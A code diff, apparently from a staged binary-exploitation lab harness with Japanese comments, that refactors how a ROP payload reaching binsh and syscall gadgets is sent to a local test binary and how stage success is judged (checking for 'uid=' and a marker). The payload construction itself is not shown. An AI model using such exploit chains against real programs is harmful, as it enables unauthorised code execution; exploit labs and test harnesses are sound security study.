@@ -50,14 +50,9 @@ def main():
     print(f"main={g('main'):#x} binsh={g('binsh_cmd'):#x} argv={g('argv_exec'):#x} "
           f"syscall={g('gadget_syscall'):#x} payload={len(payload)}B")
 
-    io = spawn(BIN, no_aslr=False)
-    io.send(payload)
-    io.shutdown("send")            # read を EOF にしてループを抜けさせる → チェーン発火
-    out = io.recvall(timeout=6)
-    rc = io.poll()
-    io.close()
-
-    text = out.decode(errors="replace")
+    text, rc = send_and_collect(
+        spawn(BIN, no_aslr=False), payload, timeout=6.0, block=False, send_raw=True
+    )
     print(text.strip()[-300:])
     if "uid=" in text and "STATIC_X64_OK" in text:
         print(stage_marker(20))
@@ -67,19 +62,5 @@ def main():
 
 
 def run() -> bool:
-    """段階を実行して成否だけを返す（CLI が RESULT 行を出す）。
-
-    旧スクリプトの `main()` は「成功なら return 0 / 失敗なら return 1」のもの、
-    何も返さず print で終わるもの、`sys.exit(0/1)` で終わるものが混在しているので、
-    3つとも同じ意味に畳む（None は成功、SystemExit はそのコード）。
-    """
-    try:
-        rc = main()
-    except SystemExit as e:
-        rc = e.code if isinstance(e.code, int) else (0 if e.code is None else 1)
-    if rc is None:            # 判定を返していない main は失敗扱い（以前は成功にしていた）
-        log.failure("main() が成否を返していない（run() が判定できない）")
-        return False
-    if isinstance(rc, bool):  # True/False を返す段階（mprotect）
-        return rc
-    return rc == 0            # 0/1 を返す段階
+    """段階を実行して成否を返す（T338）。"""
+    return run_main(main)
